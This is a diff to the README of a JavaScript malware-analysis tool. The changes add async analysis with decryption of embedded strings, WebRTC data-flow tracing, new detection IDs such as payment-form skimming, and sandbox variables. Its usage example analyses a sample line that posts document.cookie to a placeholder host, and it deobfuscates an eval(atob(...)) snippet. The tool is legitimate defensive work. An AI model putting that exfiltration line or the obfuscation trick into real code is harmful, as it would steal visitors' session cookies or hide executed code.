@@ -18,7 +18,7 @@ Try it in the browser at <https://fcavallari.github.io/jsdecoder/>. The page ana
 ```js
 import { analyze, deobfuscate, beautify, decodeStaticStrings, extractIndicators, defang, RULES } from 'jsdecoder';
 
-const report = analyze("fetch('https://example.test/upload', { body: document.cookie });");
+const report = await analyze("fetch('https://example.test/upload', { body: document.cookie });");
 console.log(report.risk, report.verdict.confidence, report.findings);
 
 const { code, layers } = deobfuscate('window["ev" + "al"](atob("YWxlcnQoMSk="))');
@@ -27,7 +27,7 @@ const decoded = decodeStaticStrings("const payload='SGVsbG8gZnJvbSBzdGF0aWMgZGF0
 console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 ```
 
-`analyze(source, { maxSourceBytes })` returns a JSON-serializable report. The default source limit is 2 MiB measured as UTF-8 bytes.
+`await analyze(source, { maxSourceBytes })` returns a JSON-serializable report. The default source limit is 2 MiB measured as UTF-8 bytes. This API is asynchronous so it can use Web Crypto; `analyzeSync()` preserves synchronous analysis without embedded-string decryption.
 
 | Field | Contents |
 | --- | --- |
@@ -38,19 +38,26 @@ console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 | `indicators` | `urls`, `websocketUrls`, `domains`, `ipAddresses`, taken from the source, the deobfuscated code and every layer. |
 | `input` | `{ kind: 'javascript' \| 'html' \| 'javascript-url', scripts, externalScripts }`, plus `unwrapped` when the text was stored database text: `{ rounds, serialized, cutAtStart, cutAtEnd }`, the levels of escaping undone, whether it holds PHP serialized data, and whether it starts or ends inside a script (which lowers the confidence to `medium`). |
 | `decodedStrings` | Printable Base64 literals and what they decode to. |
+| `decryptedStrings` | Authenticated plaintext recovered from supported encrypted strings, with the property name and source offsets. |
 | `metadata` | `sourceBytes`, `parsed` (`false` when any script could not be parsed, so no rules ran on it), `diagnostics`. |
 
 `RULES` is the rule table itself (`severity`, `points`, `category`, `title`, `description`, `example`), exported so that documentation and interfaces can be generated from it.
+
+`analyze()` automatically recovers authenticated embedded strings in the supported PBKDF2-SHA256 (100,000 iterations) and AES-256-GCM format without executing the input. It follows statically resolved object properties in JavaScript, HTML scripts and unwrapped stored text, and maps their positions back to the supplied input. Scripts are examined separately. Unsupported formats and strings whose authentication fails are omitted. Work is bounded to 16 candidates of at most 256 KiB each and 512 scripts per report; reaching a limit lowers confidence. `await decryptEmbeddedStrings(source)` and `jsdecoder decrypt sample.js --json` expose the JavaScript-only step separately.
+
+When a WebSocket constructor combines constant URL pieces with an authenticated string passed to a recognized decryption method, `analyze()` also reconstructs the endpoint in `urls` and `websocketUrls`. Unresolved pieces or reassigned properties are not guessed.
 
 ### Finding IDs
 
 | Category | IDs |
 | --- | --- |
-| Execution | `remote-code-execution-chain` (the only critical one: a WebSocket message handler that reaches an execution sink), `dynamic-code-execution`, `script-injection`, `hidden-script-source`, `hidden-frame`, `dom-injection`, `remote-import`, `blob-code-execution` |
-| Data theft | `data-exfiltration`, `form-capture`, `keystroke-capture`, `clipboard-access`, `clipboard-hijack`, `sensitive-browser-data` |
-| Network | `websocket`, `network-request`, `redirect`, `hidden-redirect`, `meta-refresh-redirect` |
+| Execution | `remote-code-execution-chain` (WebSocket handler reaches an execution sink), `webrtc-code-execution` (WebRTC message data reaches an execution sink), `dynamic-code-execution`, `script-nonce-reuse`, `script-injection`, `hidden-script-source`, `hidden-frame`, `dom-injection`, `remote-import`, `blob-code-execution` |
+| Data theft | `payment-form-skimmer`, `data-exfiltration`, `form-capture`, `keystroke-capture`, `clipboard-access`, `clipboard-hijack`, `sensitive-browser-data` |
+| Network | `websocket`, `webrtc`, `network-request`, `redirect`, `hidden-redirect`, `meta-refresh-redirect` |
 | Abuse | `wallet-interaction`, `crypto-mining` |
 | Evasion | `visitor-targeting`, `anti-debugging`, `fingerprinting`, `obfuscation`, `opaque-code` |
+
+The WebRTC trace follows data-channel message data through variables, array buffers, selected transformations including Blob/Response streams, promise callbacks and function arguments. It is a bounded, flow-insensitive static approximation: it does not prove that callbacks execute or branches are reachable, and unsupported transformations or channel setup may be missed.
 
 ## Emulation
 
@@ -72,11 +79,13 @@ How it is kept safe:
 - **Limits.** Two seconds of run time, 64 MiB of memory growth (the host refuses to enlarge the interpreter's memory past that), a bounded stack, 500 recorded actions. Every run gets a fresh interpreter instance.
 - **A worker you can end.** The interpreter checks its deadline only between interpreted steps, so a single long native operation could overrun it. The ones tried (a backtracking regular expression, sorting a million numbers) were stopped on time, so this is a backstop that no test has triggered. The CLI runs the interpreter in a worker thread and the page in a Web Worker, and each ends that worker from outside if it stops answering (`emulation.stopped` is then `killed`). If you call `emulate()` from your own code, do the same.
 
-`analyze()` is unchanged and stays purely static. `emulate` is not exported from the main entry point, so importing `jsdecoder` does not load the interpreter.
+`analyze()` remains purely static and now returns a promise; `analyzeSync()` retains the synchronous static API without decryption. `emulate` is not exported from the main entry point, so importing `jsdecoder` does not load the interpreter.
 
 `emulation.stopped` is `completed`, `timeout`, `memory`, `limit` (callbacks were still queued, or had been dropped, when the run was ended), `error` (the sample threw; the message is in `diagnostics`) or `killed`. Anything but `completed` adds a reason to the verdict and means later behaviour was not seen.
 
 The sandboxed visit claims to come from `https://www.google.com/`, because injected loaders often act only for visitors arriving from elsewhere. A sample that branches on which site that was shows one path per run: pass `{ referrer }` to `emulate` or `analyzeWithEmulation` (an http or https address, or `''` for none), use `--referrer` on the command line, or fill in the field beside the Emulate button.
+
+To supply values a loader needs, expand **Sandbox variables**, add one name and value per row, and select **Emulate**. For example, use `window.location.hostname` and `shop.example.test`. Values are strings; repeat the rows for multiple values. Direct properties of `location`, `document`, and `navigator` and ordinary global names or dotted properties are supported. In the API, pass `variables: [{ name: 'window.location.hostname', value: 'shop.example.test' }]` to `analyzeWithEmulation` or `emulate`. The emulator records generated code and analyzes it as additional layers; it observes only the execution path reached with those values. Location properties are independent, so supply `location.href` separately if a sample needs a matching URL.
 
 What emulation does not give you: it runs the code once, with made-up values for everything the page would supply, for two seconds. It calls every callback it is handed, including click, error and timer handlers, so it can show behaviour a real visit would not trigger, and it misses code behind a check that the fake environment fails. A name the page never defined is a stand-in that prints as `{unknown:name}`, so a recorded URL such as `https://{unknown:host}/x` means that part was not recovered. `eval` called directly keeps access to local variables; the calls are found by parsing, so `with`-scoped or shadowed tricks around `eval` can be missed. Code reached as `this["ev" + "al"](…)` or `Function("return this")().eval(…)` still runs in the sandbox and its requests are recorded, but its text is not listed as a layer. A sample that reads its own source back (`fn.toString()`) sees the marked `eval` calls and may behave differently. It is a WebAssembly sandbox, not a virtual machine: its safety rests on QuickJS and the WebAssembly runtime having no escape bug. For samples you believe are actively dangerous, still use an isolated machine.
 
@@ -87,6 +96,7 @@ jsdecoder analyze suspicious.js --emulate
 jsdecoder deobfuscate packed.js --emulate
 jsdecoder analyze suspicious.js --emulate --referrer https://www.facebook.com/
 jsdecoder analyze suspicious.js --emulate --referrer none
+jsdecoder analyze suspicious.js --emulate --var window.location.hostname=shop.example.test --var custom.key=value
 jsdecoder analyze suspicious.js
 jsdecoder analyze suspicious.js --json
 jsdecoder analyze suspicious.js --pretty
@@ -125,3 +135,13 @@ The test suite keeps both sides honest: `test/corpus.test.js` holds hostile snip
 Unless emulation is asked for, source is read as text and passed to a parser. The deobfuscator never calls `eval`, `Function`, `vm`, a DOM parser, or any host function chosen by the source: it works on its own model of strings, numbers and arrays, with limits on steps, depth, string size and layer count. Analysis that runs out of budget stops and lowers the confidence instead of failing. Input is capped at 2 MiB, each decoded literal at 256 KiB, and total decoded output at 1 MiB.
 
 The web page is served with a Content Security Policy that allows only its own files and forbids every network connection (`connect-src 'none'`). It allows WebAssembly compilation (`'wasm-unsafe-eval'`) for the sandbox interpreter, which is not permission to use `eval`. The policy is a second line of defence for the page; the sandbox does not depend on it, since the guest has no network API to call. A shared link carries the source in the URL fragment, which browsers do not send to servers. Do not treat static-analysis results as a sandbox or as a substitute for reviewing code in a controlled environment.
+
+### CLI analysis coverage
+
+`analyze - --json` includes `coverage` independently of risk. `parsed` means the supplied input was parsed with high confidence. `partial` preserves findings while flagging decoding loss, incomplete parsing, a fragment or limited confidence. Neither state establishes that a checkout was fully observed.
+
+With `analyze - --json --coverage` a size refusal also emits JSON with only a coverage object, state `unread` and reason `source_limit`. Exit code 2 still means a size refusal. The number of bytes observed through the first overflowing chunk is a lower bound. Without this option, stdout stays empty on refusal. Check the exit status before consuming a report.
+
+### Script review signals
+
+`socket-execution-review` and `checkout-review` group related signals within a single parsed script. They carry zero additional points. Use their locations to check the surrounding code. Co-occurrence alone is insufficient to establish data flow, unauthorized activity or payment data theft. A direct socket execution finding takes priority in the same analysis pass.
